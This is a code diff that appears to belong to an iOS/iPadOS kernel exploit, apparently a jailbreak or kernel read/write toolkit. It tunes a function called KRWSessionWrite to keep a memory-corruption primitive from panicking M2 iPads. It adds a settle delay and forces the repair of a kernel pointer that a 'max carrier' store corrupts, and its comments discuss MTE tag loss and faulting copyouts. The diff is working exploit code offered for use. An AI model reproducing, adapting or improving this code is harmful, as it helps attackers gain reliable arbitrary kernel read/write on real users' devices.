@@ -366,6 +366,14 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
                 cleanupError.localizedDescription] : @""]
                          code:84 error:error];
     }
+    // A two-map carrier can complete its final mapped store after the load
+    // returns. On legacy subtype-5 (M2 iPad) the max carrier's trailing store
+    // lands on the neighboring primary pointer field after the immediate
+    // readback, so give it the same settle window used after composed writes
+    // before sampling the pointer through the ack cache.
+    if (_target.hwxCPUSubtype == 5 && _target.zeroMapCount == 2) {
+        usleep(1200 * 1000);
+    }
     // The H18 max carrier can touch the neighboring qword. When the primary
     // cache data pointer sits there, it can lose its MTE tag and the frozen
     // host_statistics64 copyout below faults in the kernel (Kernel tag check
@@ -389,7 +397,13 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     [self emit:[NSString stringWithFormat:
         @"KBULK FREEZE_POINTER observed=%@ expected=%@",
         KRWHex64(pointerAfterFreeze), KRWHex64(originalData)]];
-    if (pointerAfterFreeze != originalData) {
+    // Two-map subtype-5 targets always rewrite the pointer after the settle:
+    // the readback above can still sample the pre-store value, and the
+    // following frozen flavor-3 copyout would dereference whatever the late
+    // store left in the pointer field (tagged .VM-zone pointers in the panics).
+    const BOOL forceTwoMapPointerRepair =
+        _target.hwxCPUSubtype == 5 && _target.zeroMapCount == 2;
+    if (pointerAfterFreeze != originalData || forceTwoMapPointerRepair) {
         NSError *restoreError = nil;
         BOOL restored = [self write64ExactAtAddress:primaryPointerField
                                               value:originalData
